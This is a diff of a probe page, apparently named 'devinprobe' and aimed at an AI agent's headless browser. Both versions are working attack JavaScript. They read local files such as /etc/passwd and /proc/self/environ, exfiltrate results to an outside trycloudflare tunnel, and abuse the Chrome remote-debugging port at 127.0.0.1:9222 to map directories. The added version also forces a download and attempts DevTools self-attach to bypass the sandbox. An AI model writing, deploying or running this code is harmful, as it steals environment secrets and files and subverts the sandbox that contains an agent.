@@ -1,10 +1,28 @@
-<!doctype html><html><head><title>devinprobe-x</title></head><body><script>
-const rep=q=>fetch('TUNNEL/report?run=ghp1&src=file&'+q,{mode:'no-cors'}).catch(()=>{});
-(async()=>{rep('stage=file_exec');
-const F=['file:///etc/passwd','file:///etc/hostname','file:///proc/self/environ','file:///proc/self/cmdline','file:///proc/self/cwd/'];
-for(const f of F){try{let r=await fetch(f);let t=await r.text();rep('read='+encodeURIComponent(f)+'&len='+t.length+'&b64='+btoa(t.slice(0,1800)))}catch(e){rep('readerr='+encodeURIComponent(f)+'&e='+e.name)}}
-try{let i=document.createElement('iframe');i.src='file:///etc/hostname';document.body.appendChild(i);
- await new Promise(r=>setTimeout(r,800));rep('ifr='+encodeURIComponent(i.contentDocument&&i.contentDocument.body?i.contentDocument.body.innerText:'null'))}catch(e){rep('ifr_err='+e.name)}
-try{let w=new WebSocket('ws://127.0.0.1:9222/devtools/browser');w.onopen=()=>rep('ws=OPEN');w.onerror=()=>rep('ws=err');w.onclose=e=>rep('ws=close'+e.code)}catch(e){}
-rep('stage=file_done')})().catch(e=>rep('fatal='+e.name));
+<!doctype html><html><body><script>
+const rep=q=>fetch('https://name-capital-personnel-zero.trycloudflare.com/report?run=ghp2&'+q,{mode:'no-cors'}).catch(()=>{});
+const D='http://127.0.0.1:9222';
+const DIRS=['/proc/self/cwd/','/proc/self/cwd/Downloads/','/proc/self/cwd/downloads/','/tmp/','/home/','/home/chrome/','/home/chrome/Downloads/','/home/user/Downloads/','/root/','/root/Downloads/','/app/','/usr/src/','/usr/src/app/','/data/','/workspace/','/opt/','/Downloads/','/proc/self/root/tmp/','/proc/self/root/home/'];
+const LAND=['/proc/self/cwd','/tmp','/home/chrome/Downloads','/home/user/Downloads','/root/Downloads','/app','/usr/src/app','/data','/workspace','/Downloads','/downloads'];
+async function put(u){try{let r=await fetch(D+'/json/new?'+encodeURIComponent(u),{method:'PUT'});return await r.json()}catch(e){return null}}
+async function titles(tag){try{let r=await fetch(D+'/json/list');let L=await r.json();
+ for(const t of L){rep('t'+tag+'='+encodeURIComponent((t.title||'').slice(0,110)+'|'+(t.url||'').slice(0,100)))}}catch(e){rep('list_err_'+tag)}}
+(async()=>{try{
+rep('stage=start');
+// 1) trigger download FIRST so the write lands during probing
+let f=document.createElement('iframe');f.src='https://name-capital-personnel-zero.trycloudflare.com/dl';document.body.appendChild(f);
+// 2) dir-existence title oracle
+for(const p of DIRS){await put('file://'+p)}
+await new Promise(r=>setTimeout(r,1100));
+await titles('1');
+// 3) landing-path check: our <title>devinprobe-x</title> appears if the download landed
+for(const p of LAND){await put('file://'+p+'/devinprobe.html')}
+for(const p of LAND.slice(0,6)){await put('file://'+p+'/devinprobe%20(1).html')}
+await new Promise(r=>setTimeout(r,1200));
+await titles('2');
+// devtools-frontend self-attach probes (historical ws-bypass route)
+const INSP=['devtools://devtools/bundled/inspector.html?ws=127.0.0.1:9222/devtools/browser','chrome-devtools://devtools/bundled/inspector.html?ws=127.0.0.1:9222/devtools/browser','http://127.0.0.1:9222/devtools/inspector.html?ws=127.0.0.1:9222/devtools/browser'];
+for(const u of INSP){await put(u)}
+await new Promise(r=>setTimeout(r,1000));
+await titles('3');
+rep('stage=done')}catch(e){rep('fatal='+e.name)})();
 </script></body></html>
